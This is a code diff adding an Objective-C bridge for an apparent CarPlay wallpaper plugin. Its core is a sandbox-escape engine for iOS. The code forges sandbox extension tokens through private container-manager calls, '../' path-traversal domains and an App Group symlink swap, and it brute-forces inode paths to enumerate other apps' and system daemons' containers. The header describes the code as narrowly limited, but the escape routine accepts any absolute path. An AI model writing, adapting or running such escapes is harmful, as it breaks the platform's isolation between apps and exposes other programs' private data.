@@ -1,0 +1,574 @@
+//
+// CarPlayKamuiCore.m
+//
+// Minimal Objective-C/C bridge for accessing the CarPlay system wallpaper cache.
+// The escape engine is adapted from KAMUI (MIT License):
+//   https://github.com/murk-sus/kamui-escape
+// KAMUI license text is distributed in plugins/carplay-wallpaper/LICENSE-KAMUI.txt.
+//
+// The code is intentionally limited to locating the CarPlayApp data container
+// and obtaining access to the fixed wallpaper-images directory. It does not
+// expose a general filesystem browser.
+//
+
+#import <Foundation/Foundation.h>
+#import <UIKit/UIKit.h>
+#import <CoreFoundation/CoreFoundation.h>
+#import <dlfcn.h>
+#import <dispatch/dispatch.h>
+#import <sys/stat.h>
+#import <sys/mount.h>
+#import <sys/fsgetpath.h>
+#import <dirent.h>
+#import <fcntl.h>
+#import <unistd.h>
+#import <errno.h>
+#import <string.h>
+#import <stdlib.h>
+#import <stdint.h>
+#import <stdio.h>
+
+static NSString *const kCPKMGGroup = @"systemgroup.com.apple.mobilegestaltcache";
+static NSString *const kCPKMGCaches = @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches";
+static NSString *const kCPKCarPlayCacheRelative = @"Library/Caches/MappedImageCache/com.apple.CarPlayApp.wallpaper-images";
+static NSString *const kCPKContainerDefaultsKey = @"CarPlayKamuiContainerPathV1";
+
+static NSString *gCPKGroupID;
+static NSString *gCPKGroupRoot;
+
+#pragma mark - App group resolution
+
+static NSString *CPKGroupID(void) {
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        // Read the app's own entitlements so the escape works with whatever
+        // App Group the current signature has, rather than a hardcoded ID.
+        void *security = dlopen("/System/Library/Frameworks/Security.framework/Security", RTLD_NOW);
+        typedef CFTypeRef (*CPKTaskCreate)(CFAllocatorRef);
+        typedef CFTypeRef (*CPKCopyEntitlement)(CFTypeRef, CFStringRef, CFErrorRef *);
+        CPKTaskCreate create = (CPKTaskCreate)dlsym(RTLD_DEFAULT, "SecTaskCreateFromSelf");
+        if (!create && security) create = (CPKTaskCreate)dlsym(security, "SecTaskCreateFromSelf");
+        CPKCopyEntitlement copy = (CPKCopyEntitlement)dlsym(RTLD_DEFAULT, "SecTaskCopyValueForEntitlement");
+        if (!copy && security) copy = (CPKCopyEntitlement)dlsym(security, "SecTaskCopyValueForEntitlement");
+
+        if (create && copy) {
+            CFTypeRef task = create(kCFAllocatorDefault);
+            if (task) {
+                CFTypeRef value = copy(task, CFSTR("com.apple.security.application-groups"), NULL);
+                if (value && CFGetTypeID(value) == CFArrayGetTypeID()) {
+                    CFArrayRef groups = (CFArrayRef)value;
+                    for (CFIndex i = 0; i < CFArrayGetCount(groups); i++) {
+                        CFTypeRef item = CFArrayGetValueAtIndex(groups, i);
+                        if (!item || CFGetTypeID(item) != CFStringGetTypeID()) continue;
+                        NSString *candidate = (__bridge NSString *)item;
+                        NSURL *container = [[NSFileManager defaultManager]
+                            containerURLForSecurityApplicationGroupIdentifier:candidate];
+                        if (container.path.length) {
+                            gCPKGroupID = [candidate copy];
+                            gCPKGroupRoot = [container.path copy];
+                            break;
+                        }
+                    }
+                }
+                if (value) CFRelease(value);
+                CFRelease(task);
+            }
+        }
+
+        if (!gCPKGroupID) {
+            NSString *plistGroup = [[NSBundle mainBundle] objectForInfoDictionaryKey:@"BuickWidgetAppGroup"];
+            if (plistGroup.length) {
+                NSURL *container = [[NSFileManager defaultManager]
+                    containerURLForSecurityApplicationGroupIdentifier:plistGroup];
+                if (container.path.length) {
+                    gCPKGroupID = [plistGroup copy];
+                    gCPKGroupRoot = [container.path copy];
+                }
+            }
+        }
+
+        if (!gCPKGroupID) {
+            NSString *fallback = @"group.com.buick.lacrosse3d.widget";
+            NSURL *container = [[NSFileManager defaultManager]
+                containerURLForSecurityApplicationGroupIdentifier:fallback];
+            if (container.path.length) {
+                gCPKGroupID = [fallback copy];
+                gCPKGroupRoot = [container.path copy];
+            }
+        }
+    });
+    return gCPKGroupID;
+}
+
+static NSString *CPKGroupRoot(void) {
+    if (!gCPKGroupRoot) CPKGroupID();
+    return gCPKGroupRoot;
+}
+
+#pragma mark - Managed container APIs
+
+typedef void *CPKXPCObject;
+typedef CPKXPCObject (*CPKXPCStringCreate)(const char *);
+typedef void (*CPKXPCRelease)(CPKXPCObject);
+typedef void *(*CPKQueryCreate)(void);
+typedef void (*CPKQuerySetU64)(void *, uint64_t);
+typedef void (*CPKQuerySetObject)(void *, CPKXPCObject);
+typedef void (*CPKQuerySetCString)(void *, const char *);
+typedef void *(*CPKQueryGetOne)(void *);
+typedef char *(*CPKCopyToken)(void *);
+typedef const char *(*CPKGetPath)(void *);
+typedef void (*CPKFree)(void *);
+typedef int64_t (*CPKConsume)(const char *);
+typedef int64_t (*CPKReleaseToken)(int64_t);
+typedef void *(*CPKLastError)(void *);
+typedef const char *(*CPKErrorMessage)(void *);
+typedef int (*CPKErrorPosix)(void *);
+
+typedef struct {
+    void *handle;
+    CPKQueryCreate create;
+    CPKQuerySetU64 setClass;
+    CPKQuerySetObject setIdentifiers;
+    CPKQuerySetObject setGroupIdentifiers;
+    CPKQuerySetU64 setFlags;
+    CPKQuerySetU64 setPart;
+    CPKQuerySetCString setDomain;
+    CPKQueryGetOne getOne;
+    CPKCopyToken copyToken;
+    CPKGetPath getPath;
+    CPKFree queryFree;
+    CPKConsume consume;
+    CPKReleaseToken releaseToken;
+    CPKLastError lastError;
+    CPKErrorMessage errorMessage;
+    CPKErrorPosix errorPosix;
+} CPKMCM;
+
+static CPKMCM gCPKMCM;
+static CPKXPCStringCreate pCPKXPCStringCreate;
+static CPKXPCRelease pCPKXPCRelease;
+static int gCPKTraversalState = 0;
+
+static void *CPKSymbol(void *handle, const char *name, const char *alternate) {
+    void *symbol = dlsym(handle, name);
+    if (!symbol && alternate) symbol = dlsym(handle, alternate);
+    return symbol;
+}
+
+static BOOL CPKLoadMCM(void) {
+    if (gCPKMCM.create) return YES;
+    memset(&gCPKMCM, 0, sizeof(gCPKMCM));
+    gCPKMCM.handle = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
+    if (!gCPKMCM.handle) return NO;
+
+    gCPKMCM.create = (CPKQueryCreate)CPKSymbol(gCPKMCM.handle, "container_query_create", NULL);
+    gCPKMCM.setClass = (CPKQuerySetU64)CPKSymbol(gCPKMCM.handle, "container_query_set_class", NULL);
+    gCPKMCM.setIdentifiers = (CPKQuerySetObject)CPKSymbol(gCPKMCM.handle, "container_query_set_identifiers", NULL);
+    gCPKMCM.setGroupIdentifiers = (CPKQuerySetObject)CPKSymbol(gCPKMCM.handle, "container_query_set_group_identifiers", NULL);
+    gCPKMCM.setFlags = (CPKQuerySetU64)CPKSymbol(gCPKMCM.handle, "container_query_operation_set_flags", "container_query_set_flags");
+    gCPKMCM.setPart = (CPKQuerySetU64)CPKSymbol(gCPKMCM.handle, "container_query_operation_set_part", "container_query_set_part");
+    gCPKMCM.setDomain = (CPKQuerySetCString)CPKSymbol(gCPKMCM.handle, "container_query_operation_set_part_domain", "container_query_set_part_domain");
+    gCPKMCM.getOne = (CPKQueryGetOne)CPKSymbol(gCPKMCM.handle, "container_query_get_single_result", NULL);
+    gCPKMCM.copyToken = (CPKCopyToken)CPKSymbol(gCPKMCM.handle, "container_copy_sandbox_token", NULL);
+    gCPKMCM.getPath = (CPKGetPath)CPKSymbol(gCPKMCM.handle, "container_object_get_path", NULL);
+    gCPKMCM.queryFree = (CPKFree)CPKSymbol(gCPKMCM.handle, "container_query_free", NULL);
+    gCPKMCM.consume = (CPKConsume)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    gCPKMCM.releaseToken = (CPKReleaseToken)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
+    gCPKMCM.lastError = (CPKLastError)CPKSymbol(gCPKMCM.handle, "container_query_get_last_error", NULL);
+    gCPKMCM.errorMessage = (CPKErrorMessage)CPKSymbol(gCPKMCM.handle, "container_error_get_message", NULL);
+    gCPKMCM.errorPosix = (CPKErrorPosix)CPKSymbol(gCPKMCM.handle, "container_error_get_posix_errno", NULL);
+    pCPKXPCStringCreate = (CPKXPCStringCreate)dlsym(RTLD_DEFAULT, "xpc_string_create");
+    pCPKXPCRelease = (CPKXPCRelease)dlsym(RTLD_DEFAULT, "xpc_release");
+    return YES;
+}
+
+static BOOL CPKMCMReady(void) {
+    return gCPKMCM.create && gCPKMCM.setClass && gCPKMCM.setPart &&
+           gCPKMCM.getOne && gCPKMCM.queryFree && gCPKMCM.copyToken &&
+           gCPKMCM.consume && gCPKMCM.releaseToken && pCPKXPCStringCreate &&
+           (gCPKMCM.setIdentifiers || gCPKMCM.setGroupIdentifiers);
+}
+
+static void CPKLogQueryError(void *query) {
+    if (!query || !gCPKMCM.lastError) return;
+    void *error = gCPKMCM.lastError(query);
+    if (!error) return;
+    int posix = gCPKMCM.errorPosix ? gCPKMCM.errorPosix(error) : 0;
+    const char *message = gCPKMCM.errorMessage ? gCPKMCM.errorMessage(error) : NULL;
+    NSLog(@"[CarPlayKamui] query error posix=%d %s", posix, message ? message : "(none)");
+}
+
+#pragma mark - File system helpers
+
+static void CPKRecover(NSString *path, NSString *backup) {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    if (![fm fileExistsAtPath:backup]) return;
+    [fm removeItemAtPath:path error:nil];
+    if (![fm moveItemAtPath:backup toPath:path error:nil]) {
+        NSLog(@"[CarPlayKamui] recover %@ -> %@ failed", backup, path);
+    }
+}
+
+static BOOL CPKSwapPath(NSString *path, NSString *target, NSString *backup) {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    [fm removeItemAtPath:backup error:nil];
+    if ([fm fileExistsAtPath:path]) {
+        if (![fm moveItemAtPath:path toPath:backup error:nil]) return NO;
+    }
+    unlink(path.fileSystemRepresentation);
+    errno = 0;
+    if (symlink(target.fileSystemRepresentation, path.fileSystemRepresentation) != 0) {
+        NSLog(@"[CarPlayKamui] symlink %@ -> %@ failed errno=%d", path, target, errno);
+        if ([fm fileExistsAtPath:backup]) [fm moveItemAtPath:backup toPath:path error:nil];
+        return NO;
+    }
+    return YES;
+}
+
+static void CPKRestorePath(NSString *path, NSString *backup) {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    if ([fm fileExistsAtPath:backup]) {
+        [fm removeItemAtPath:path error:nil];
+        if (![fm moveItemAtPath:backup toPath:path error:nil]) {
+            NSLog(@"[CarPlayKamui] restore %@ -> %@ failed", backup, path);
+        }
+        return;
+    }
+    if ([fm fileExistsAtPath:path]) {
+        struct stat st;
+        if (lstat(path.fileSystemRepresentation, &st) == 0 && S_ISLNK(st.st_mode)) {
+            [fm removeItemAtPath:path error:nil];
+        }
+    }
+    if (![fm fileExistsAtPath:path]) {
+        [fm createDirectoryAtPath:path withIntermediateDirectories:YES attributes:nil error:nil];
+    }
+}
+
+// Enumerate top-level entries under a directory using fsgetpath. This is the
+// same approach KAMUI's BQTool uses to avoid direct directory reads outside the
+// app sandbox.
+static char *CPKListTopLevel(const char *path, int64_t maxInode) {
+    struct statfs fs;
+    if (statfs(path, &fs) != 0) return NULL;
+    fsid_t fsid = fs.f_fsid;
+    size_t capacity = 65536;
+    size_t length = 0;
+    size_t pathLength = strlen(path);
+    char *output = malloc(capacity);
+    if (!output) return NULL;
+    output[0] = '\0';
+    char buffer[1200];
+
+    for (uint64_t inode = 1; inode <= (uint64_t)maxInode; inode++) {
+        ssize_t n = fsgetpath(buffer, sizeof(buffer), &fsid, inode);
+        if (n <= 0) continue;
+        const char *candidate = buffer;
+        if (strncmp(candidate, "/private/var/", 13) == 0) candidate += 8;
+        if (strncmp(candidate, path, pathLength) != 0 || candidate[pathLength] != '/') continue;
+        if (strchr(candidate + pathLength + 1, '/')) continue;
+        size_t needed = strlen(candidate) + 2;
+        if (length + needed > capacity) {
+            capacity *= 2;
+            char *grown = realloc(output, capacity);
+            if (!grown) break;
+            output = grown;
+        }
+        length += snprintf(output + length, capacity - length, "%s\n", candidate);
+    }
+    return output;
+}
+
+#pragma mark - Escape engine
+
+static NSString *CPKDots(int count) {
+    NSMutableArray<NSString *> *parts = [NSMutableArray array];
+    for (int i = 0; i < count; i++) [parts addObject:@".."];
+    return [parts componentsJoinedByString:@"/"];
+}
+
+static int64_t CPKQueryEscape(uint64_t containerClass, NSString *identifier, BOOL group,
+                              uint64_t part, NSString *domain, uint64_t flags,
+                              NSString **pathOut) {
+    if (!CPKMCMReady() || !identifier.length) return -2;
+    void *query = gCPKMCM.create();
+    if (!query) return -2;
+    gCPKMCM.setClass(query, containerClass);
+    CPKXPCObject xpcString = pCPKXPCStringCreate ? pCPKXPCStringCreate(identifier.UTF8String) : NULL;
+    if (group && gCPKMCM.setGroupIdentifiers) gCPKMCM.setGroupIdentifiers(query, xpcString);
+    else if (gCPKMCM.setIdentifiers) gCPKMCM.setIdentifiers(query, xpcString);
+    else if (gCPKMCM.setGroupIdentifiers) gCPKMCM.setGroupIdentifiers(query, xpcString);
+    if (gCPKMCM.setPart) gCPKMCM.setPart(query, part);
+    if (domain.length && gCPKMCM.setDomain) gCPKMCM.setDomain(query, domain.UTF8String);
+    if (gCPKMCM.setFlags) gCPKMCM.setFlags(query, flags);
+    if (xpcString && pCPKXPCRelease) pCPKXPCRelease(xpcString);
+
+    void *result = gCPKMCM.getOne(query);
+    NSString *resolvedPath = nil;
+    if (result && gCPKMCM.getPath) {
+        const char *path = gCPKMCM.getPath(result);
+        if (path) resolvedPath = [NSString stringWithUTF8String:path];
+    }
+    char *token = (result && gCPKMCM.copyToken) ? gCPKMCM.copyToken(result) : NULL;
+    int64_t handle = (token && gCPKMCM.consume) ? gCPKMCM.consume(token) : -5;
+    if (!result) CPKLogQueryError(query);
+    if (token) free(token);
+    gCPKMCM.queryFree(query);
+    if (handle >= 0 && pathOut) *pathOut = resolvedPath;
+    return handle;
+}
+
+static int64_t CPKEscapeBySymlink(NSString *target, NSString **linkOut) {
+    NSString *groupRoot = CPKGroupRoot();
+    NSString *groupId = CPKGroupID();
+    if (!groupRoot.length || !groupId.length) return -1;
+
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSString *library = [groupRoot stringByAppendingPathComponent:@"Library"];
+    NSString *caches = [library stringByAppendingPathComponent:@"Caches"];
+    NSString *backup = [library stringByAppendingPathComponent:@"Caches.bqtool"];
+    [fm createDirectoryAtPath:library withIntermediateDirectories:YES attributes:nil error:nil];
+    CPKRecover(library, [groupRoot stringByAppendingPathComponent:@"Library.bq_orig"]);
+    CPKRecover(caches, backup);
+    if (![fm fileExistsAtPath:caches]) {
+        [fm createDirectoryAtPath:caches withIntermediateDirectories:YES attributes:nil error:nil];
+    }
+    if (!CPKSwapPath(caches, target, backup)) {
+        CPKRestorePath(caches, backup);
+        return -2;
+    }
+
+    NSOperatingSystemVersion os = NSProcessInfo.processInfo.operatingSystemVersion;
+    BOOL isIOS26AppGroup = os.majorVersion == 26 &&
+        [target containsString:@"/var/mobile/Containers/Shared/AppGroup"];
+    uint64_t flags = isIOS26AppGroup ? 0x800000000ULL : 0x8100000000ULL;
+    NSString *resolvedPath = nil;
+    int64_t handle = CPKQueryEscape(7, groupId, YES, 3, @"", flags, &resolvedPath);
+    if (handle >= 0) {
+        if (linkOut) *linkOut = caches;
+        return handle;
+    }
+    CPKRestorePath(caches, backup);
+    return handle;
+}
+
+static int64_t CPKEscape(NSString *target, NSString **linkOut) {
+    if (!target.length) return -1;
+    if (!CPKLoadMCM()) return -2;
+    int64_t lastError = -1;
+
+    // Class-13 part-domain traversal. Works on some builds where that path is
+    // not patched and does not need an App Group.
+    if (gCPKTraversalState >= 0 && target.isAbsolutePath) {
+        NSString *domain = [CPKDots(12) stringByAppendingString:target];
+        NSString *path = nil;
+        int64_t handle = CPKQueryEscape(13, kCPKMGGroup, YES, 3, domain, 0x8100000000ULL, &path);
+        if (handle >= 0) {
+            gCPKTraversalState = 1;
+            if (linkOut) *linkOut = path ?: target;
+            return handle;
+        }
+        gCPKTraversalState = -1;
+        lastError = handle;
+    }
+
+    // Class-7 App Group part-directory symlink, used by KAMUI on current iOS.
+    NSString *groupId = CPKGroupID();
+    if (groupId.length) {
+        NSString *link = nil;
+        int64_t handle = CPKEscapeBySymlink(target, &link);
+        if (handle >= 0) {
+            if (linkOut) *linkOut = link;
+            return handle;
+        }
+        lastError = handle;
+    }
+
+    // Direct MobileGestalt query used by some older builds.
+    if ([target isEqualToString:kCPKMGCaches]) {
+        NSString *path = nil;
+        int64_t handle = CPKQueryEscape(13, kCPKMGGroup, YES, 3, @"", 0x8100000000ULL, &path);
+        if (handle >= 0) {
+            if (linkOut) *linkOut = path ?: target;
+            return handle;
+        }
+        lastError = handle;
+    }
+
+    // Older class-12 geod traversal fallback.
+    if (target.isAbsolutePath) {
+        NSString *domain = [CPKDots(12) stringByAppendingString:target];
+        NSString *path = nil;
+        int64_t handle = CPKQueryEscape(12, @"com.apple.geod", NO, 3, domain, 0x8100000000ULL, &path);
+        if (handle >= 0) {
+            if (linkOut) *linkOut = path ?: target;
+            return handle;
+        }
+        lastError = handle;
+    }
+    return lastError;
+}
+
+static void CPKEndEscape(int64_t handle) {
+    if (handle >= 0 && gCPKMCM.releaseToken) gCPKMCM.releaseToken(handle);
+    NSString *groupRoot = CPKGroupRoot();
+    if (!groupRoot.length) return;
+    NSString *library = [groupRoot stringByAppendingPathComponent:@"Library"];
+    NSString *caches = [library stringByAppendingPathComponent:@"Caches"];
+    NSString *backup = [library stringByAppendingPathComponent:@"Caches.bqtool"];
+    CPKRestorePath(caches, backup);
+}
+
+static BOOL CPKPrepare(void) {
+    if (!CPKLoadMCM() || !CPKMCMReady()) return NO;
+    return CPKGroupID().length > 0 && CPKGroupRoot().length > 0;
+}
+
+#pragma mark - CarPlay container discovery
+
+static NSString *CPKFindCarPlayContainer(void) {
+    // Fast path: the container path found on a previous run.
+    NSString *cached = [[NSUserDefaults standardUserDefaults] stringForKey:kCPKContainerDefaultsKey];
+    if (cached.length) {
+        NSString *link = nil;
+        int64_t handle = CPKEscape(cached, &link);
+        if (handle >= 0) {
+            NSString *cacheDir = [link stringByAppendingPathComponent:kCPKCarPlayCacheRelative];
+            struct stat st;
+            BOOL present = stat(cacheDir.fileSystemRepresentation, &st) == 0 && S_ISDIR(st.st_mode);
+            CPKEndEscape(handle);
+            if (present) return cached;
+        }
+        [[NSUserDefaults standardUserDefaults] removeObjectForKey:kCPKContainerDefaultsKey];
+    }
+
+    NSArray<NSString *> *roots = @[
+        @"/var/mobile/Containers/Data/Application",
+        @"/var/containers/Data/System",
+        @"/var/mobile/Containers/Data/InternalDaemon",
+        @"/var/mobile/Containers/Data/PluginKitPlugin",
+    ];
+
+    // Some container-manager builds allow a class-7 token on the application
+    // root itself. Try that first: it avoids an fsgetpath scan per container.
+    for (NSString *root in roots) {
+        NSString *rootLink = nil;
+        int64_t rootHandle = CPKEscape(root, &rootLink);
+        if (rootHandle < 0) continue;
+
+        NSMutableArray<NSString *> *children = [NSMutableArray array];
+        NSError *listError = nil;
+        NSArray<NSString *> *items = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:rootLink error:&listError];
+        if (items) {
+            for (NSString *item in items) {
+                NSString *candidate = [root stringByAppendingPathComponent:item];
+                NSString *cacheDir = [rootLink stringByAppendingPathComponent:item];
+                cacheDir = [cacheDir stringByAppendingPathComponent:kCPKCarPlayCacheRelative];
+                struct stat st;
+                if (stat(cacheDir.fileSystemRepresentation, &st) == 0 && S_ISDIR(st.st_mode)) {
+                    [children addObject:candidate];
+                    break;
+                }
+            }
+        }
+        CPKEndEscape(rootHandle);
+        if (children.count) {
+            NSString *found = children.firstObject;
+            [[NSUserDefaults standardUserDefaults] setObject:found forKey:kCPKContainerDefaultsKey];
+            [[NSUserDefaults standardUserDefaults] synchronize];
+            return found;
+        }
+    }
+
+    for (NSString *root in roots) {
+        char *listing = CPKListTopLevel(root.fileSystemRepresentation, 400000);
+        if (!listing) continue;
+        NSString *listingString = [NSString stringWithUTF8String:listing];
+        free(listing);
+        NSArray<NSString *> *candidates = [listingString componentsSeparatedByString:@"\n"];
+        for (NSString *candidate in candidates) {
+            if (!candidate.length) continue;
+            @autoreleasepool {
+                NSString *link = nil;
+                int64_t handle = CPKEscape(candidate, &link);
+                if (handle < 0) continue;
+                NSString *cacheDir = [link stringByAppendingPathComponent:kCPKCarPlayCacheRelative];
+                struct stat st;
+                BOOL present = stat(cacheDir.fileSystemRepresentation, &st) == 0 && S_ISDIR(st.st_mode);
+                CPKEndEscape(handle);
+                if (present) {
+                    [[NSUserDefaults standardUserDefaults] setObject:candidate forKey:kCPKContainerDefaultsKey];
+                    [[NSUserDefaults standardUserDefaults] synchronize];
+                    return candidate;
+                }
+            }
+        }
+    }
+    return nil;
+}
+
+#pragma mark - Public C API
+
+static void CPKSetError(char **errorOut, NSString *message) {
+    if (!errorOut) return;
+    const char *utf8 = message.UTF8String ?: "unknown error";
+    *errorOut = strdup(utf8);
+}
+
+int64_t CarPlayKamuiOpenWallpaperDirectory(char **linkOut, char **errorOut) {
+    if (linkOut) *linkOut = NULL;
+    if (errorOut) *errorOut = NULL;
+
+    if (!CPKPrepare()) {
+        CPKSetError(errorOut, @"App Group 或系统容器接口不可用；请确认重签时保留了 App Group 权限，且运行在 iOS 27 环境");
+        return -2;
+    }
+
+    NSString *container = CPKFindCarPlayContainer();
+    if (!container) {
+        CPKSetError(errorOut, @"未找到 CarPlayApp 的系统壁纸缓存；请先连接 CarPlay 并在 CarPlay 设置中选择一次系统壁纸以生成缓存");
+        return -4;
+    }
+
+    NSString *target = [container stringByAppendingPathComponent:kCPKCarPlayCacheRelative];
+    NSString *link = nil;
+    int64_t handle = CPKEscape(target, &link);
+    if (handle < 0) {
+        CPKSetError(errorOut, @"CarPlay 壁纸缓存访问授权失败；请确认系统版本兼容并重试");
+        return -3;
+    }
+
+    struct stat st;
+    if (!link.length || stat(link.fileSystemRepresentation, &st) != 0 || !S_ISDIR(st.st_mode)) {
+        CPKEndEscape(handle);
+        CPKSetError(errorOut, @"CarPlay 壁纸缓存目录当前不存在或未能读取");
+        return -5;
+    }
+
+    if (!linkOut) {
+        CPKEndEscape(handle);
+        return -6;
+    }
+    char *copied = strdup(link.fileSystemRepresentation);
+    if (!copied) {
+        CPKEndEscape(handle);
+        CPKSetError(errorOut, @"内存不足，未能返回壁纸目录路径");
+        return -6;
+    }
+    *linkOut = copied;
+    return handle;
+}
+
+void CarPlayKamuiClose(int64_t handle) {
+    CPKEndEscape(handle);
+}
+
+void CarPlayKamuiFree(char *pointer) {
+    if (pointer) free(pointer);
+}
+
+char *CarPlayKamuiCopyGroupID(void) {
+    NSString *group = CPKGroupID();
+    if (!group.length) return NULL;
+    return strdup(group.UTF8String);
+}
